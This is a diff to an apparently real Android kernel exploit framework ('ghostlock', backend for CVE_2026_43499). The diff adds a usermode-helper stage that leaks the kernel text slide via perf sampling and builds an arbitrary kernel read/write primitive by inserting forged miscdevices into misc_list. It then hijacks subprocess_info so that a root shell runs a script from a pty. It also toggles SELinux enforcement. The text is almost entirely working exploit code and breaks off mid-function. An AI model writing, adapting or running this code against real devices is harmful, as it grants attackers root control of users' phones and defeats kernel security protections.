@@ -11,6 +11,8 @@
 
 #include "session/backend/cve_2026_43499_backend.hpp"
 
+#include <cstdio>
+#include <cstring>
 #include <thread>
 
 #include "attack/ops.hpp"
@@ -33,13 +35,21 @@
 #include "vrko/vrko_tag.h"
 
 #include <fcntl.h>
+#include <poll.h>
+#include <sys/ioctl.h>
+#include <sys/mman.h>
+#include <sys/prctl.h>
 #include <sys/stat.h>
+#include <sys/sysmacros.h>
 #include <unistd.h>
 
 #include <array>
+#include <atomic>
 #include <climits>
 #include <cstdint>
 #include <cstdio>
+#include <cstdlib>
+#include <cstring>
 #include <optional>
 #include <string>
 #include <string_view>
@@ -311,6 +321,1360 @@ namespace ghostlock::session::backend {
             }
             /* the last write can land after its verify read */
             return verify(context) > 0;
+        }
+
+        /* --- KDP-safe stage ------------------------------------------------
+         * Replaces W2+W3 when the profile carries the extractor's `umh.*`
+         * facts. The chain is: perf-sampled slide -> three comm threads +
+         * a pty -> the argv array and forged completion in the profile's
+         * page-free scratch window -> the static host's subprocess_info
+         * fields (func last) -> the host's trigger -> the helper executes
+         * "/system/bin/sh -c '. /dev/pts/N'" as root -> the script writes the
+         * marker and restores SELinux -> the host fields are restored.
+         *
+         * Nothing here writes a credential, a page, a heap object, or the
+         * protected rodata. The only value writes are mapped pointers (or
+         * zero); the route's Value mode is the vehicle. */
+        struct UmhCommTask {
+            std::atomic<uintptr_t> task{0};
+            std::atomic<int32_t> done{0};
+            std::atomic<bool> stop{false};
+        };
+
+        template <class M>
+        bool umh_write(ExploitSession &session, uintptr_t target, uintptr_t value,
+                       const char *desc) {
+            if (target == 0) {
+                pr_warning("umh stage: %s target is null\n", desc);
+                return false;
+            }
+            const memory::WriteRequest request =
+                    value ? memory::WriteRequest::make_value(target, value)
+                          : memory::WriteRequest::make(
+                                    target, memory::WriteMode::Zero, 1);
+            for (int32_t attempt = 0; attempt < 3; attempt++) {
+                if (Cve2026_43499Policy::attack_write<M>(session, request, desc)) {
+                    pr_info("[T+%.0fms] umh %s ok\n", attack::timer_ms(), desc);
+                    return true;
+                }
+                support::discard_prebuilt_page();
+                usleep(100000);
+            }
+            pr_warning("umh stage: %s write failed after 3 attempts\n", desc);
+            return false;
+        }
+
+        /* Fail closed on a missing fact: has_umh() guarantees every one of
+         * these, but clang-tidy cannot see across the predicate. The guard is
+         * local so the checked access is explicit. */
+        template <class T>
+        T required(const std::optional<T> &value) {
+            if (!value.has_value()) {
+                pr_error("umh stage: required fact missing; aborting\n");
+                std::abort();
+            }
+            return *value;
+        }
+
+        /* The carrier's two fds speak the protocol the QEMU gate exercised
+         * (external/port/kdp-carrier-qemu/): D.data = &C.data, so a write to
+         * fdD retargets C.data; a write to fdC stores at C.data, and a read of
+         * fdC returns *(C.data) through simple_attr_read + debugfs_u64_get. */
+        bool carrier_fd_write(int32_t fd, uintptr_t value) {
+            char buf[32];
+            const int32_t n = snprintf(buf, sizeof(buf), "0x%zx\n",
+                                       static_cast<size_t>(value));
+            if (n <= 0 || static_cast<size_t>(n) >= sizeof(buf)) return false;
+            /* Lab diagnostic: syscall-level trace of the engine writes, so a
+             * panic inside one is attributable (GHOSTLOCK_LAB_ENGINE_TRACE). */
+            const bool lab = getenv("GHOSTLOCK_LAB_ENGINE_TRACE") != nullptr;
+            if (lab) {
+                pr_info("lab: engine fd_write begin fd=%d value=0x%zx\n", fd,
+                        static_cast<size_t>(value));
+                fflush(stdout);
+            }
+            const ssize_t w = write(fd, buf, static_cast<size_t>(n));
+            if (lab) {
+                pr_info("lab: engine fd_write done fd=%d ret=%zd errno=%d\n", fd, w,
+                        errno);
+                fflush(stdout);
+            }
+            return w == n;
+        }
+
+        bool carrier_write(int32_t fd_c, int32_t fd_d, uintptr_t target,
+                           uintptr_t value) {
+            return carrier_fd_write(fd_d, target) && carrier_fd_write(fd_c, value);
+        }
+
+        bool carrier_read(int32_t fd_c, int32_t fd_d, uintptr_t address,
+                          uintptr_t *out) {
+            const bool lab = getenv("GHOSTLOCK_LAB_ENGINE_TRACE") != nullptr;
+            if (!carrier_fd_write(fd_d, address)) return false;
+            if (lseek(fd_c, 0, SEEK_SET) != 0) return false;
+            char buf[64];
+            if (lab) {
+                pr_info("lab: engine read begin fd=%d\n", fd_c);
+                fflush(stdout);
+            }
+            const ssize_t n = read(fd_c, buf, sizeof(buf) - 1);
+            if (lab) {
+                pr_info("lab: engine read done n=%zd errno=%d\n", n, errno);
+                fflush(stdout);
+            }
+            if (n <= 0) return false;
+            buf[n] = 0;
+            *out = static_cast<uintptr_t>(strtoull(buf, nullptr, 16));
+            return true;
+        }
+
+        /* Two major-10 nodes the app can open, with distinct minors. The
+         * carrier needs them because misc_open returns the first minor match:
+         * two opens of one node both bind C, so fd_d must be opened on a
+         * second node that D shadows. The pair is the user's per-device choice
+         * (devices.<id>.umh_carrier_nodes) or the explicit lab env; there is
+         * no compiled fallback. A missing, non-major-10, unopenable or
+         * duplicate pair refuses the stage (fail closed). Known-hot nodes
+         * (ashmem, metis on some ROMs, ...) are hidden in the app's picker
+         * because an ambient open of the fake minor panics; see
+         * docs/analysis/umh-carrier-node-selection-plan.md. */
+        bool probe_carrier_nodes(const char **path, uint32_t *minor_out,
+                                 const char **path2, uint32_t *minor2_out) {
+            /* static: the returned lab paths outlive this call */
+            static char lab_nodes_buf[128];
+            memset(lab_nodes_buf, 0, sizeof(lab_nodes_buf));
+            const char *pair[2] = {nullptr, nullptr};
+            const char *lab_nodes = getenv("GHOSTLOCK_LAB_CARRIER_NODES");
+            if (lab_nodes != nullptr && lab_nodes[0] != 0) {
+                if (strlen(lab_nodes) >= sizeof(lab_nodes_buf)) {
+                    pr_error("umh stage: GHOSTLOCK_LAB_CARRIER_NODES is too "
+                             "long; refusing the stage\n");
+                    return false;
+                }
+                memcpy(lab_nodes_buf, lab_nodes, strlen(lab_nodes) + 1);
+                char *sep = strchr(lab_nodes_buf, ':');
+                if (sep == nullptr || sep == lab_nodes_buf || sep[1] == 0) {
+                    pr_error("umh stage: GHOSTLOCK_LAB_CARRIER_NODES must be "
+                             "p1:p2; refusing the stage\n");
+                    return false;
+                }
+                *sep = 0;
+                pair[0] = lab_nodes_buf;
+                pair[1] = sep + 1;
+            } else {
+                const auto &nodes = g_exploit_session.profile.umh_carrier_nodes();
+                if (nodes.size() == 2) {
+                    pair[0] = nodes[0].c_str();
+                    pair[1] = nodes[1].c_str();
+                }
+            }
+            if (pair[0] == nullptr || pair[1] == nullptr ||
+                pair[0][0] != '/' || pair[1][0] != '/') {
+                pr_error("umh stage: no carrier-node pair "
+                         "(devices.<id>.umh_carrier_nodes or "
+                         "GHOSTLOCK_LAB_CARRIER_NODES); refusing the stage\n");
+                return false;
+            }
+            for (int32_t i = 0; i < 2; i++) {
+                struct stat st {};
+                if (stat(pair[i], &st) != 0 || !S_ISCHR(st.st_mode) ||
+                    major(st.st_rdev) != 10) {
+                    pr_error("umh stage: carrier node %s is not a major-10 "
+                             "char device; refusing the stage\n", pair[i]);
+                    return false;
+                }
+                const uint32_t node_minor =
+                        static_cast<uint32_t>(minor(st.st_rdev));
+                if (i == 1 && node_minor == *minor_out) {
+                    pr_error("umh stage: carrier nodes %s and %s share minor "
+                             "%u; refusing the stage\n", pair[0], pair[1],
+                             node_minor);
+                    return false;
+                }
+                /* A missed insert leaves both carrier fds on this real device,
+                 * and the oracle reads through them: the node must return
+                 * promptly rather than block. O_NONBLOCK rides every later
+                 * open of this path for the same reason. */
+                support::UniqueFd probe(open(pair[i],
+                                             O_RDWR | O_NONBLOCK | O_CLOEXEC));
+                if (!probe.valid()) {
+                    pr_error("umh stage: carrier node %s not openable errno=%d; "
+                             "refusing the stage\n", pair[i], errno);
+                    return false;
+                }
+                char sink[8];
+                const ssize_t probed = read(probe.get(), sink, sizeof(sink));
+                if (probed > 0) {
+                    pr_info("umh stage: carrier node %s reads %zd bytes\n",
+                            pair[i], probed);
+                }
+                probe.reset();
+                if (i == 0) {
+                    *path = pair[0];
+                    *minor_out = node_minor;
+                } else {
+                    *path2 = pair[1];
+                    *minor2_out = node_minor;
+                }
+            }
+            return true;
+        }
+
+        /* misc_proc_show() walks misc_list and prints minor+name only -- no
+         * open, no fops dereference, so it is safe against a list the insert
+         * just changed. After W1 SELinux is permissive, so the app may read it
+         * (measured on the diting: the AVC is logged with permissive=1). A
+         * parking insert that missed stores nothing (the [11] store needs our
+         * owner = fake_task|1), so the head is unchanged and the read is safe;
+         * a head equal to C's minor therefore means our page was delivered. */
+        bool carrier_head_minor(int32_t *minor_out) {
+            int fd = open("/proc/misc", O_RDONLY | O_CLOEXEC);
+            if (fd < 0) return false;
+            char buf[256];
+            const ssize_t n = read(fd, buf, sizeof(buf) - 1);
+            close(fd);
+            if (n <= 0) return false;
+            buf[n] = 0;
+            char *end = nullptr;
+            const long value = strtol(buf, &end, 10);
+            if (end == buf) return false;
+            *minor_out = static_cast<int32_t>(value);
+            return true;
+        }
+
+        /* The delivery probe's read channel: `/proc/sys/kernel/random/poolsize`
+         * is a read-only (0444) proc_dointvec entry in the pure-file leaf
+         * table `random_table`, which is registered in place (the base
+         * `kern_table` file entries are copied at boot and unreadable to a
+         * write), so the read is one inline 32-bit load from whatever its
+         * `data` points at. */
+        bool read_delivery_sysctl(int32_t *value_out) {
+            const int fd = open("/proc/sys/kernel/random/poolsize", O_RDONLY | O_CLOEXEC);
+            if (fd < 0) return false;
+            char buf[64];
+            const ssize_t n = read(fd, buf, sizeof(buf) - 1);
+            close(fd);
+            if (n <= 0) return false;
+            buf[n] = 0;
+            char *end = nullptr;
+            const long value = strtol(buf, &end, 10);
+            if (end == buf) return false;
+            *value_out = static_cast<int32_t>(value);
+            return true;
+        }
+
+        /* One random sentinel per attempt: a stale payload from an earlier
+         * attempt carries a different value, and zero is refused so a zeroed
+         * page cannot read as delivered. */
+        uint32_t delivery_sentinel() {
+            uint32_t value = 0;
+            if (syscall(SYS_getrandom, &value, sizeof(value), 0) !=
+                static_cast<long>(sizeof(value))) {
+                struct timespec ts{};
+                clock_gettime(CLOCK_MONOTONIC, &ts);
+                value = static_cast<uint32_t>(ts.tv_nsec) ^
+                        (static_cast<uint32_t>(ts.tv_sec) << 12) ^
+                        (static_cast<uint32_t>(getpid()) << 16);
+            }
+            if (value == 0 || value == 65536) value ^= 0x5bd1e995U;
+            return value;
+        }
+
+        /* K probe writes per carrier attempt (operator decision 2026-12-12):
+         * a write miss is a safe false negative and a delivered page is worth
+         * retrying on. */
+        constexpr int32_t kDeliveryProbeAttempts = 3;
+
+        /* Recover the 2 MB text slide from the sampled IPs. Every sampled IP
+         * is inside text; one of the profile's slide symbols is in the same
+         * function, so `ip - symbol_offset` masked down to its 2 MB page is
+         * the text base (or one page above when the function crosses the
+         * boundary, hence the second candidate). The true base collects a
+         * vote from every sample; a shifted one does not. */
+        bool umh_derive_slide(const profile::UmhFacts &umh,
+                              const attack::PerfProbe &probe, uintptr_t link_base,
+                              uintptr_t *slide_out) {
+            if (probe.ip_count <= 0) {
+                pr_warning("umh stage: no perf IP samples\n");
+                return false;
+            }
+            if ((link_base & 0x1fffffU) != 0) {
+                pr_warning("umh stage: link base 0x%016zx is not 2 MB aligned\n",
+                           link_base);
+                return false;
+            }
+            std::array<uint64_t, 6> offsets{};
+            int32_t no = 0;
+            const auto take = [&](const std::optional<uint64_t> &value) {
+                if (value.has_value() && no < static_cast<int32_t>(offsets.size())) {
+                    offsets[static_cast<size_t>(no++)] = *value;
+                }
+            };
+            take(umh.slide.getpid);
+            take(umh.slide.el0_svc_common);
+            take(umh.slide.syscall_trace_enter);
+            take(umh.slide.invoke_syscall);
+            take(umh.slide.do_el0_svc);
+            take(umh.slide.el0t_64_sync_handler);
+            if (no == 0) {
+                pr_warning("umh stage: the profile carries no slide symbol\n");
+                return false;
+            }
+            struct Vote {
+                uintptr_t base;
+                int32_t count;
+            };
+            std::array<Vote, 64> votes{};
+            int32_t nv = 0;
+            const auto add = [&](uintptr_t base) {
+                for (int32_t i = 0; i < nv; i++) {
+                    if (votes[static_cast<size_t>(i)].base == base) {
+                        votes[static_cast<size_t>(i)].count++;
+                        return;
+                    }
+                }
+                if (nv < static_cast<int32_t>(votes.size())) {
+                    votes[static_cast<size_t>(nv)].base = base;
+                    votes[static_cast<size_t>(nv)].count = 1;
+                    nv++;
+                }
+            };
+            for (int32_t i = 0; i < probe.ip_count; i++) {
+                const uint64_t ip = probe.ips[static_cast<size_t>(i)];
+                for (int32_t j = 0; j < no; j++) {
+                    if (ip < offsets[static_cast<size_t>(j)]) continue;
+                    /* The true base is 2 MB aligned, so an IP sampled inside
+                     * the function gives exactly `ip - symbol_offset`; no
+                     * page-boundary alternative exists. Voting the lower
+                     * 2 MB page as well (the old rule) made every correct
+                     * sample vote twice and let noise decide the tie: the
+                     * diting run landed 2 MB low, proven by the kernel's own
+                     * misc_list ADRP (0xffffffd27eca7ea0 - 0x28a7ea0 =
+                     * 0xffffffd27c400000 against the derived 0xffffffd27c200000).
+                     *
+                     * Gate the vote on the sample actually being in function
+                     * j: in-function the residual is the sample's distance
+                     * from that function's entry (bytes), while a cross-pair
+                     * leaves 2 MB minus the inter-function gap. Without it,
+                     * 6.6's four adjacent syscall-path offsets
+                     * (syscall_trace_enter 0x1b10c, do_el0_svc 0x2a97c,
+                     * el0_svc_common 0x2a9a4, invoke_syscall 0x2aaac) made
+                     * every sample in a lower function vote for the 2 MB page
+                     * BELOW the true base against each higher sibling; those
+                     * cross-votes outnumbered the self-votes and both sampled
+                     * OnePlus boots voted 2 MB low. 64 KiB sits far above
+                     * these entry functions and far below any cross-pair. */
+                    const uint64_t delta = ip - offsets[static_cast<size_t>(j)];
+                    const uintptr_t base =
+                            static_cast<uintptr_t>(delta) &
+                            ~static_cast<uintptr_t>(0x1fffffU);
+                    if (delta - static_cast<uint64_t>(base) >= 0x10000ULL) {
+                        continue;
+                    }
+                    add(base);
+                }
+            }
+            int32_t best = -1;
+            int32_t best_count = 0;
+            for (int32_t i = 0; i < nv; i++) {
+                if (votes[static_cast<size_t>(i)].count > best_count) {
+                    best_count = votes[static_cast<size_t>(i)].count;
+                    best = i;
+                }
+            }
+            if (best < 0 || best_count < 2) {
+                pr_warning("umh stage: no slide vote (best %d/%d IPs)\n", best_count,
+                           probe.ip_count);
+                return false;
+            }
+            const uintptr_t base = votes[static_cast<size_t>(best)].base;
+            if (base < link_base || ((base - link_base) & 0x1fffffU) != 0) {
+                pr_warning("umh stage: slide candidate 0x%016zx is not above the "
+                           "link base 0x%016zx\n",
+                           base, link_base);
+                return false;
+            }
+            *slide_out = base - link_base;
+            pr_info("umh stage: slide 0x%zx from %d IPs (base 0x%016zx)\n",
+                    *slide_out, best_count, base);
+            return true;
+        }
+
+        template <class M>
+        StageResult umh_stage(ExploitSession &session, VictimChain &chain) {
+            (void)chain;
+            const profile::TargetProfile &profile = session.profile;
+            const profile::UmhFacts &umh = profile.umh();
+            if (!profile.has_umh()) return StageResult::Failed;
+            const auto scratch = profile.w1_scratch_image();
+            if (!scratch.has_value()) {
+                pr_warning("umh stage: the profile has no page-free scratch region\n");
+                return StageResult::Failed;
+            }
+            constexpr uint64_t kArgvOff = 0x200;
+            constexpr uint64_t kCompOff = 0x300;
+            const uintptr_t kimage = kernel::KIMAGE_TEXT_BASE;
+            const auto data_alias = [&](uint64_t image_offset) -> uintptr_t {
+                return session.addresses.data_alias(
+                        kimage + static_cast<uintptr_t>(image_offset));
+            };
+            const uintptr_t link_base =
+                    static_cast<uintptr_t>(static_cast<int64_t>(kimage) +
+                                           required(umh.text_base_delta));
+            const uintptr_t argv_alias = data_alias(*scratch + kArgvOff);
+            const uintptr_t comp_alias = data_alias(*scratch + kCompOff);
+            if (argv_alias == 0 || comp_alias == 0) {
+                pr_warning("umh stage: scratch aliases unresolved\n");
+                return StageResult::Failed;
+            }
+
+            /* Lab hook (QEMU guest, nokaslr): the TCG guest's perf samples do
+             * not yield the comm task vote, and its page-free anchor route is
+             * crash-prone, so the lab skips the pty/comm/slide construction and
+             * uses the link base as text_base. The insert and the carrier are
+             * what the harness measures. Never set outside a lab guest. */
+            const bool lab_insert_only = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_UMH_INSERT_ONLY");
+                return v != nullptr && v[0] == '1';
+            }();
+
+            /* The pty must exist before thread C's comm can name it. */
+            support::UniqueFd master;
+            char dot[32] = {};
+            if (!lab_insert_only) {
+                master.reset(open("/dev/ptmx", O_RDWR | O_NOCTTY | O_CLOEXEC));
+                if (!master.valid()) {
+                    pr_warning("umh stage: /dev/ptmx failed errno=%d\n", errno);
+                    return StageResult::Failed;
+                }
+                int32_t unlock = 0;
+                ioctl(master.get(), TIOCSPTLCK, &unlock);
+                int32_t ptn = 0;
+                ioctl(master.get(), TIOCGPTN, &ptn);
+                char pts[32] = {};
+                snprintf(pts, sizeof(pts), "/dev/pts/%d", ptn);
+                snprintf(dot, sizeof(dot), ". %s", pts);
+                if (strlen(dot) >= 16) {
+                    pr_warning("umh stage: comm string '%s' exceeds TASK_COMM_LEN\n",
+                               dot);
+                    return StageResult::Failed;
+                }
+
+                const std::string script =
+                        "echo ok > '" + session.runtime.home_dir +
+                        "/.umh-stage-ok'\nsetenforce 1\nexit 0\n";
+                if (write(master.get(), script.data(), script.size()) !=
+                    static_cast<ssize_t>(script.size())) {
+                    pr_warning("umh stage: pty script write failed errno=%d\n", errno);
+                    return StageResult::Failed;
+                }
+            }
+            const std::string marker = session.runtime.home_dir + "/.umh-stage-ok";
+            unlink(marker.c_str());
+
+            /* Three comm carriers. Each finds its own task through perf; the
+             * strings are the helper's path/argv (TASK_COMM_LEN 16). */
+            UmhCommTask comm_a;
+            UmhCommTask comm_b;
+            UmhCommTask comm_c;
+            attack::PerfProbe probe_a{};
+            const auto comm_body = [](UmhCommTask *slot, const char *name,
+                                      attack::PerfProbe *probe) {
+                prctl(PR_SET_NAME, name, 0, 0, 0);
+                attack::PerfProbe result = attack::perf_probe();
+                slot->task.store(result.task, std::memory_order_relaxed);
+                if (probe != nullptr) *probe = result;
+                slot->done.store(1, std::memory_order_release);
+                while (!slot->stop.load(std::memory_order_acquire)) usleep(20000);
+            };
+            std::thread ta;
+            std::thread tb;
+            std::thread tc;
+            const auto stop_threads = [&]() {
+                comm_a.stop.store(true);
+                comm_b.stop.store(true);
+                comm_c.stop.store(true);
+                if (ta.joinable()) ta.join();
+                if (tb.joinable()) tb.join();
+                if (tc.joinable()) tc.join();
+            };
+            if (!lab_insert_only) {
+                ta = std::thread(comm_body, &comm_a, "/system/bin/sh", &probe_a);
+                for (int32_t i = 0;
+                     i < 100 && comm_a.done.load(std::memory_order_acquire) == 0;
+                     i++) {
+                    usleep(20000);
+                }
+                if (comm_a.task.load(std::memory_order_relaxed) == 0) {
+                    pr_warning(
+                            "umh stage: perf could not find the /system/bin/sh task\n");
+                    comm_a.stop.store(true);
+                    if (ta.joinable()) ta.join();
+                    return StageResult::Failed;
+                }
+                tb = std::thread(comm_body, &comm_b, "-c", nullptr);
+                tc = std::thread(comm_body, &comm_c, dot, nullptr);
+                for (int32_t i = 0; i < 100; i++) {
+                    if (comm_b.done.load(std::memory_order_acquire) != 0 &&
+                        comm_c.done.load(std::memory_order_acquire) != 0) {
+                        break;
+                    }
+                    usleep(20000);
+                }
+                if (comm_b.task.load(std::memory_order_relaxed) == 0 ||
+                    comm_c.task.load(std::memory_order_relaxed) == 0) {
+                    pr_warning("umh stage: perf could not find a comm task\n");
+                    stop_threads();
+                    return StageResult::Failed;
+                }
+            }
+
+            uintptr_t slide = 0;
+            if (!lab_insert_only &&
+                !umh_derive_slide(umh, probe_a, link_base, &slide)) {
+                stop_threads();
+                return StageResult::Failed;
+            }
+            uintptr_t text_base = link_base + slide;
+            /* Lab lever (2026-12-04): on this 6.6.66 image the perf vote lands
+             * one 2 MiB slot below _text on both sampled boots (voted base
+             * 0x...6200000 / 0x...0c00000 vs the true 0x...6400000 /
+             * 0x...0e00000: every profile symbol offset says so), so every
+             * profile text pointer is 2 MiB off and the first fops call traps
+             * KCFI (measured at vfs_write + f_op->write). With the lab root and
+             * kptr_restrict=0 the true base can be recovered from kallsyms:
+             * simple_attr_write's runtime address minus the profile's offset.
+             * Env-gated -- the product cannot read kallsyms. */
+            if (const char *v = getenv("GHOSTLOCK_LAB_SLIDE_FROM_KALLSYMS")) {
+                if (v[0] == '1' && umh.carrier.simple_attr_write.has_value() &&
+                    umh.carrier.simple_attr_write.value() != 0) {
+                    FILE *ksym = fopen("/proc/kallsyms", "re");
+                    if (ksym != nullptr) {
+                        char line[256];
+                        unsigned long long addr = 0;
+                        char type = 0;
+                        char name[160];
+                        while (fgets(line, sizeof(line), ksym) != nullptr) {
+                            if (sscanf(line, "%llx %c %159s", &addr, &type, name) == 3 &&
+                                strcmp(name, "simple_attr_write") == 0) {
+                                const uintptr_t cand =
+                                        static_cast<uintptr_t>(addr) -
+                                        static_cast<uintptr_t>(
+                                                umh.carrier.simple_attr_write.value());
+                                if (addr != 0 && (cand & 0x1fffffULL) == 0) {
+                                    pr_info("lab: kallsyms text_base=0x%zx "
+                                            "(slide base=0x%zx)\n",
+                                            static_cast<size_t>(cand),
+                                            static_cast<size_t>(text_base));
+                                    text_base = cand;
+                                }
+                                break;
+                            }
+                        }
+                        fclose(ksym);
+                    }
+                }
+            }
+            const uintptr_t comm_off = profile::task_comm_off();
+            uintptr_t path = 0;
+            uintptr_t arg0 = 0;
+            uintptr_t arg1 = 0;
+            uintptr_t arg2 = 0;
+            if (lab_insert_only) {
+                pr_warning("lab: umh insert-only; comm/slide skipped, text_base="
+                           "link base\n");
+                path = kernel::INIT_TASK + comm_off;
+                arg0 = path;
+                arg1 = path;
+                arg2 = path;
+            } else {
+                path = comm_a.task.load() + comm_off;
+                arg0 = path;
+                arg1 = comm_b.task.load() + comm_off;
+                arg2 = comm_c.task.load() + comm_off;
+            }
+
+            /* Host choice: binder's trigger is a plain open/close (no seccomp
+             * risk); key_gc is the clean-tail host but its syscalls may be
+             * filtered and a SIGSYS would kill the run. The plan's diagnostic
+             * can promote key_gc once the filter is known. */
+            const profile::UmhHostFacts *host = nullptr;
+            const char *host_name = "";
+            if (umh.binder.symbol.has_value() && umh.binder.symbol.value() != 0) {
+                host = &umh.binder;
+                host_name = "binder";
+            } else if (umh.key_gc.symbol.has_value() &&
+                       umh.key_gc.symbol.value() != 0) {
+                host = &umh.key_gc;
+                host_name = "key_gc";
+            }
+            if (host == nullptr) {
+                pr_warning("umh stage: no usable host in the profile\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            const uint64_t host_off = required(host->symbol);
+            pr_info("umh stage: host=%s text_base=0x%016zx path=0x%016zx\n", host_name,
+                    text_base, path);
+
+            /* --- the page carrier: miscdevice/simple_attr -------------------
+             * The text `work.func` cannot be stored by the page-free route
+             * (plan §9). One prepared payload page holds controller C and data
+             * D; one page-free Value write puts C at the head of misc_list;
+             * two fds then store (and read) arbitrary kernel words with no
+             * collateral. The list is unlinked, walked back to its true head,
+             * relinked, and restored exactly. */
+            const profile::UmhCarrierFacts &cf = umh.carrier;
+            const char *carrier_path = nullptr;
+            const char *carrier_path2 = nullptr;
+            uint32_t carrier_minor = 0;
+            uint32_t carrier_minor2 = 0;
+            if (!probe_carrier_nodes(&carrier_path, &carrier_minor,
+                                     &carrier_path2, &carrier_minor2)) {
+                pr_warning("umh stage: need two app-openable major-10 misc "
+                           "nodes with distinct minors\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            const uintptr_t misc_target = data_alias(required(cf.misc_list));
+            const uintptr_t misc_va = text_base + required(cf.misc_list);
+            const uintptr_t uinput_list =
+                    text_base + required(cf.uinput_misc) + required(cf.miscdevice_list);
+            if (misc_target == 0) {
+                pr_warning("umh stage: misc_list alias unresolved\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            /* The delivery probe's channel and its end state (plan §3.3): the
+             * entry's data field is the write target; every path leaves it at
+             * the W1 scratch word (`alias(scratch) + 0x100`, the value W1's own
+             * write carries). */
+            const uintptr_t delivery_target =
+                    data_alias(required(umh.delivery.entry_data));
+            const uintptr_t scratch_value = data_alias(*scratch) + 0x100;
+            if (delivery_target == 0 || scratch_value == 0x100 ||
+                required(umh.delivery.entry_data) == 0) {
+                pr_warning("umh stage: delivery probe channel unresolved\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            /* The probe must not read or write the candidate page, so it can
+             * only run on the page-free route (the profile's anchor + W1
+             * scratch). Without it attack_write would spray or reuse a page,
+             * which is the unsafe shape the probe exists to replace. */
+            if (!support::page_free_run()) {
+                pr_error("umh stage: the delivery probe needs the page-free "
+                         "route (reason=%s); refusing the stage\n",
+                         support::page_free_reason());
+                stop_threads();
+                return StageResult::Failed;
+            }
+            support::CarrierPagePlan plan{};
+            plan.active = true;
+            plan.minor = carrier_minor;
+            plan.second_minor = carrier_minor2;
+            /* Lab diagnostic (2026-12-03): give the fake miscdevices minors
+             * that match no real node, so ambient system opens of
+             * /dev/ashmem (127) / /dev/uinput (223) walk past them. Isolates
+             * whether a landed insert's device panic is an ambient misc_open
+             * binding the fake fops. */
+            if (const char *v = getenv("GHOSTLOCK_LAB_FAKE_MINOR")) {
+                const int n = atoi(v);
+                if (n > 0 && n < 1 << 20) plan.minor = static_cast<uint32_t>(n);
+            }
+            if (const char *v = getenv("GHOSTLOCK_LAB_FAKE_SECOND_MINOR")) {
+                const int n = atoi(v);
+                if (n > 0 && n < 1 << 20) plan.second_minor = static_cast<uint32_t>(n);
+            }
+            plan.set = text_base + required(cf.debugfs_u64_set);
+            plan.get = text_base + required(cf.debugfs_u64_get);
+            plan.write = text_base + required(cf.simple_attr_write);
+            plan.read = text_base + required(cf.simple_attr_read);
+            plan.llseek = text_base + required(cf.default_llseek);
+            plan.uinput_list = uinput_list;
+            plan.misc_list = misc_va;
+            plan.miscdevice_minor = required(cf.miscdevice_minor);
+            plan.miscdevice_fops = required(cf.miscdevice_fops);
+            plan.miscdevice_list = required(cf.miscdevice_list);
+            plan.simple_attr_set = required(cf.simple_attr_set);
+            plan.simple_attr_data = required(cf.simple_attr_data);
+            plan.simple_attr_fmt = required(cf.simple_attr_fmt);
+            plan.simple_attr_mutex = required(cf.simple_attr_mutex);
+            plan.fops_owner = required(cf.fops_owner);
+            plan.fops_llseek = required(cf.fops_llseek);
+            plan.fops_read = required(cf.fops_read);
+            plan.fops_write = required(cf.fops_write);
+            pr_info("umh stage: carrier node=%s minor=%u second=%s minor=%u "
+                    "misc=0x%zx uinput=0x%zx\n",
+                    carrier_path, carrier_minor, carrier_path2, carrier_minor2,
+                    misc_target, uinput_list);
+
+            /* The pre-spray route probe (a page-free parked write to the same
+             * head.prev word) completed on every attempt it reached (runs
+             * 50/52/56/57: pulse ok, `pselect returned` at +30 ms, clean route,
+             * parked) and was removed once it had proved the fork+park
+             * machinery sound; it only added a parked child and its PI residue
+             * before the insert. */
+
+            /* Lab lever: the post-route disarms are a second PI walk over the
+             * just-reused stack frame. GHOSTLOCK_LAB_SKIP_DISARM=1 skips both
+             * for this fork only (the earlier W1 route keeps its disarm, whose
+             * ghost would otherwise poison the page spray). Diagnostic; never
+             * set by the product. */
+            const bool lab_skip_disarm = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_SKIP_DISARM");
+                return v != nullptr && v[0] == '1';
+            }();
+            if (lab_skip_disarm) {
+                pr_warning("lab: insert disarms skipped "
+                           "(GHOSTLOCK_LAB_SKIP_DISARM=1)\n");
+            }
+
+            /* The insert is the one page-coupled step, and the route's `clean`
+             * does not say whether the write landed. Bring the carrier up,
+             * prove it with a read oracle before any host write, and retry the
+             * page lottery only when the evidence says the insert missed. A
+             * passed oracle forbids any further insert (a second one would
+             * double-link the list). The oracle writes a marker into the
+             * anchor scratch (the argv0 slot, which the host overwrites later)
+             * and reads it back through the carrier: a real device cannot fake
+             * it, and it does not depend on SELinux state, which a lab guest
+             * may skip.
+             *
+             * The insert runs in a forked child that parks: the child's fresh
+             * mm keeps its futex state clean (an in-process second route reuses
+             * W1's stale waiter and freezes at the requeue), and the parked
+             * child keeps the stamped waiter's kernel stack alive after the
+             * route -- the reference driver's shape. */
+            const uintptr_t oracle_target = argv_alias;
+            constexpr uintptr_t kOracleMarker = 0x9e3779b97f4a7c15ULL;
+            int32_t carrier_attempts = 3;
+            /* Lab lever: the page-delivery rate is the quantity under
+             * measurement and 3 attempts cannot see it. Bounded; never set by
+             * the product. */
+            if (const char *v = getenv("GHOSTLOCK_LAB_CARRIER_ATTEMPTS")) {
+                const int requested = atoi(v);
+                if (requested > 0 && requested <= 64) {
+                    carrier_attempts = requested;
+                }
+            }
+            support::UniqueFd fd_c;
+            support::UniqueFd fd_d;
+            uintptr_t page_base = 0;
+            int32_t fdc = -1;
+            int32_t fdd = -1;
+            bool carrier_ready = false;
+            /* Pre-open oracle: /proc/misc's head is the real list's first
+             * minor until our insert puts C there. Readable only while
+             * permissive (i.e. after W1); when the read fails, fall back to
+             * the get-enable discriminator below. */
+            int32_t baseline_head = -1;
+            const bool head_gate_useful =
+                    carrier_head_minor(&baseline_head) &&
+                    baseline_head != static_cast<int32_t>(plan.minor);
+            if (!head_gate_useful) {
+                pr_info("umh stage: /proc/misc gate unavailable (head=%d)\n",
+                        baseline_head);
+            }
+            /* Lab lever (2026-12-03): park after a chosen carrier step with
+             * every fd and the reclaim sockets held, so a panic inside the next
+             * step is distinguishable from the dangling-misc_list crash that a
+             * normal return/process exit causes after a landed insert.
+             * GHOSTLOCK_LAB_STOP_AT=postroute|head|open|get|oracle. */
+            const char *lab_trace_env = getenv("GHOSTLOCK_LAB_CARRIER_TRACE");
